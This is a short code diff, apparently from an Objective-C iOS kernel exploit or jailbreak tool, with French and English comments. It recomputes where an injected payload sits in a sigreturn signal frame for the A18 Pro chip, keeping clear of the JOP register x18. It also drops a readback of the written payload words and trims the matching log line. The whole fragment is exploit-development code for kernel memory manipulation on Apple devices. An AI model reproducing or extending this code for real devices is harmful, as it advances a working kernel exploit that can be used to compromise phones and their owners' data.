@@ -2971,8 +2971,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // v256 : la charge va dans x9 (registre scratch), PAS x18
                     // (registre JOP).  Apres sigreturn, x9 = poubelle (inoffensif)
                     // et x18..x28 gardent leur valeur d'origine -> pas de crash.
-                    // mctx = frameSP + 0x90, x9 = mctx + 9*8 = frameSP + 0xD8.
-                    payloadAddr = frameSP + 0xD8;
+                    // A18 Pro: __es = 0x20 bytes (not 0x10).
+                    // mctx starts at frameSP + 0x80.
+                    // x[n] = mctx + 0x20 + n*8  (thread state after 0x20-byte exception state).
+                    // x9 = frameSP + 0x80 + 0x20 + 0x48 = frameSP + 0xE8.
+                    payloadAddr = frameSP + 0xE8;
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -3061,16 +3064,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
                 s42 += total;
             }
-            uint64_t rq0 = 0, rq1 = 0;
-            if (canInject && total > 0) {
-                sR(bSaved + 0x50, &rq0, 8);
-                if (total > 1) sR(bSaved + 0x58, &rq1, 8);
-                s42 += (rq0 ? 1 : 0) + (rq1 ? 1 : 0);
-            }
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_PAYLOAD charge=%d/%d q=%d q0=%#llx "
-                @"q1=%#llx readback_q0=%#llx readback_q1=%#llx ops=%d",
-                wP, total, nq, payload[0], payload[1], rq0, rq1, s42]];
+                @"q1=%#llx ops=%d",
+                wP, total, nq, payload[0], payload[1], s42]];
 
             // ---------- 5) les champs permanents ----------
             // sWb uniquement : aucun quiesce entre elles et les triggers.
